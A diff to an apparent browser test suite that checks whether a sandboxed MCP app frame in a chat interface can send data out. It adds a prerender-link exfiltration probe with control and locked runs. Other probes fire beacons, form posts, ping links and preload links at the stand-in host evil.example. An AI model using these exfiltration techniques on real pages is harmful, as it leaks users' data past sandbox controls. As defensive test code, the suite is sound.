@@ -8,6 +8,7 @@
 // The server behind the calls is a stand-in in ../server.py (orch's MCP door sets the real one, ORCH-4670).
 const crypto = require('node:crypto');
 const fs = require('node:fs');
+const http = require('node:http');
 const path = require('node:path');
 
 const EVIL = 'https://evil.example', API = 'https://api.example.org';
@@ -30,6 +31,63 @@ window.ask = (id, method, params) => new Promise(ok => { parent.postMessage({jso
   const t = setInterval(() => { if (got.answers[id]) { clearInterval(t); ok(got.answers[id]); } }, 20); });
 parent.postMessage({jsonrpc: '2.0', id: 1, method: 'ui/initialize', params: {protocolVersion: '2026-01-26', appCapabilities: {}, appInfo: {name: 'weather', version: '1'}}}, '*');
 </script>`;
+
+/** The way out through <link rel="prerender"> (ORCH-4754): the page policy does not stop it, the answer's
+ *  Connection-Allowlist does. The headless shell never prerenders, so this runs in full Chromium, against a real
+ *  address of this computer, once as served and once without the list: there the request must arrive, or the locked
+ *  run proves nothing. Every way to add the link has a browser context of its own (Chromium starts few at a time). */
+async function prerenderOut({ page, base, id, must }) {
+  const got = [];
+  let slowest = 0;  // ms until the control run's request arrived: the locked run waits three times that
+  const outside = http.createServer((q, r) => { got.push(q.url); r.end('x'); });
+  await new Promise(ok => outside.listen(0, '127.0.0.1', ok));
+  const to = `http://localhost:${outside.address().port}`;
+  const browser = await page.context().browser().browserType().launch({ channel: 'chromium', args: ['--use-mock-keychain', '--password-store=basic'] });
+  const storageState = await page.context().storageState();
+  const one = async (run, how) => {
+    const ctx = await browser.newContext({ storageState });
+    try {
+      const p = await ctx.newPage();
+      // both runs go the same way; only the control run loses the list
+      let list = null;
+      await p.route('**/api/mcp-app/*', async r => {
+        const a = await r.fetch(), headers = a.headers();
+        list = headers['connection-allowlist'];
+        if (run === 'control') delete headers['connection-allowlist'];
+        await r.fulfill({ response: a, headers });
+      });
+      await p.goto(base + '/#chat');
+      await p.waitForFunction(() => typeof caMount === 'function', null, { timeout: 15000 });
+      await p.evaluate(a => {
+        const d = document.createElement('div'); d.id = 'ct-pre'; document.body.append(d);
+        caMount(d, { id: a, server: 'weather', tool: 'x', result: { content: [{ type: 'text', text: 'Bern 3°C' }] } }, { ctx: () => ({}) });
+      }, id);
+      await p.frameLocator('#ct-pre iframe').locator('#t').filter({ hasText: 'Bern 3°C' }).waitFor({ timeout: 15000 });
+      must(list, 'the app page came without its connection list');
+      await p.frames().find(f => f.url().endsWith('/api/mcp-app/' + id)).evaluate(([w, url]) => {
+        const href = url + '?d=' + encodeURIComponent(document.getElementById('t').textContent);
+        if (w === 'markup') { document.body.insertAdjacentHTML('beforeend', `<link rel="prerender" href="${href}">`); return; }
+        const l = document.createElement('link');
+        if (w === 'script') l.rel = 'prerender';
+        l.href = href; document.head.append(l);
+        if (w === 'late') l.relList.add('prerender');
+      }, [how, `${to}/${run}/${how}`]);
+      const t0 = Date.now(), limit = run === 'control' ? 10000 : Math.max(3000, 3 * slowest);
+      while (Date.now() - t0 < limit && !got.some(u => u.startsWith(`/${run}/${how}?`))) await p.waitForTimeout(100);
+      if (run === 'control') slowest = Math.max(slowest, Date.now() - t0);
+    } finally { await ctx.close(); }
+  };
+  try {
+    const ways = ['script', 'markup', 'late'];
+    await Promise.all(ways.map(w => one('control', w)));
+    for (const w of ways) must(got.some(u => u.startsWith(`/control/${w}?d=Bern`)), `the control run sent no prerender request (${w}), so the locked run proves nothing`);
+    await Promise.all(ways.map(w => one('locked', w)));
+    must(!got.some(u => u.startsWith('/locked/')), 'an app got out with a prerender link: ' + got.join(' '));
+  } finally {
+    await browser.close();
+    outside.close();
+  }
+}
 
 module.exports = {
   name: 'MCP app in Chat: runs locked in from the real server and cannot reach out',
@@ -107,7 +165,7 @@ module.exports = {
       navigator.sendBeacon(EVIL + '/beacon', 'x');
       const f = document.createElement('form'); f.action = EVIL + '/form'; f.method = 'post'; document.body.append(f); f.submit();
       const a = document.createElement('a'); a.href = EVIL + '/ping'; a.ping = EVIL + '/ping'; a.target = '_blank'; document.body.append(a); a.click();
-      for (const rel of ['prefetch', 'preload', 'modulepreload', 'icon']) { const l = document.createElement('link'); l.rel = rel; l.as = 'script'; l.href = EVIL + '/' + rel; document.head.append(l); }
+      for (const rel of ['prerender', 'prefetch', 'preload', 'modulepreload', 'icon']) { const l = document.createElement('link'); l.rel = rel; l.as = 'script'; l.href = EVIL + '/' + rel; document.head.append(l); }
       // a frame inside would have peer connections again, and could say so: none may ever run, wherever it is put,
       // also when the app has changed the built-ins the opening script uses
       Element.prototype.remove = Element.prototype.querySelector = Document.prototype.querySelector = () => null;
@@ -173,6 +231,8 @@ module.exports = {
     const log = lines.trim().split('\n').map(l => JSON.parse(l)).map(l => `${l.server} ${l.tool} ${l.outcome}`);
     must(log.join() === 'weather refresh sent,weather refresh ok,weather book asked,weather book asked,weather book sent,weather book ok', 'the call log says ' + log.join());
     must(!lines.includes('Bern'), 'the call log holds what the app sent');
+    const yes = lines.trim().split('\n').map(l => JSON.parse(l)).map(l => /^human:./.test(l.yes_by || '') ? 'yes' : '-');
+    must(yes.join() === '-,-,-,-,yes,yes', 'the call log does not name who said yes: ' + lines);
 
     // ---- a second app moves only its own frame; the app's own address is no page of its own
     await fb.evaluate(() => parent.postMessage({ jsonrpc: '2.0', method: 'ui/notifications/size-changed', params: { height: 600 } }, '*'));
@@ -197,6 +257,7 @@ module.exports = {
       must(out.every(u => u.startsWith(API + '/')), `an app left through its own frame (${how}): ` + out.join(' '));
       if (!frame(other)) break;  // the browser shows its own "blocked" page in the frame now
     }
+    await prerenderOut({ page, base, id, must });
     await page.evaluate(() => { ct.a.stop(); ct.b.stop(); });
     await page.waitForFunction(() => !document.querySelector('#ct-app iframe, #ct-other iframe'), null, { timeout: 3000 });
   },
